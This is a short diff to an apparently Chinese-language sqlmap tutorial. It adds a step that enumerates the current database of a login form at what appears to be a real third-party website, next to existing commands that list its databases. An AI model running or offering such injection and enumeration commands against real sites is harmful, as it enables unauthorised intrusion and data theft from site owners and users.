@@ -45,6 +45,11 @@ sqlmap -u http://vip.fj0730.cn/login.asp --forms
 ```
 sqlmap -u http://vip.fj0730.cn/login.asp --forms --dbs
 ```
+ 查找当前的数据库
+```
+root@Kali：~# sqlmap -u http://vip.fj0730.cn/login.asp --forms --current-db
+```
+
 
 ### 检测注入点是否可用
 ```
